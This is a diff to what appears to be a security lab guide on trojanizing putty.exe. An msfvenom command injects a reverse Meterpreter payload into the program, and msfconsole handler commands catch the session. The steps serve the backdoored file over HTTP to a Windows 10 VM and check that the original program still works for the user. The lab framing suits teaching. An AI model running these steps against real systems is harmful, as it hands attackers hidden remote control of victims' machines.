@@ -328,6 +328,14 @@ sudo msfvenom -a x86 --platform windows -x putty.exe -k -p windows/meterpreter/r
 * Output Screenshot:
 <img width="1509" height="902" alt="image" src="https://github.com/user-attachments/assets/60ae22eb-c5b4-4981-8459-545097a04cf5" />
 
+***
+
+
+4. Set up your Metasploit listener to receive the connection. The practical flow is:
+* Listener running in its own tab (handler waiting)
+* HTTP server running in its own tab (serving /var/www)
+* Then over on [Windows 10 VM], download puttyX.exe and run it
+
 * Since we have selected a `reverse meterpreter` payload, we need to setup the exploit handler to handle the connection back to our attacking (Kali) machine:
 ```
 msfconsole -q
@@ -338,7 +346,10 @@ set LPORT 5555
 exploit
 ```
 
-4. Set up your Metasploit listener to receive the connection  
+* Output Screenshot:
+
+
+
 5. Execute the backdoored program on your Windows 10 VM  
 6. Verify that a Meterpreter session is established  
 7. Verify that the original program still functions normally for the end user  
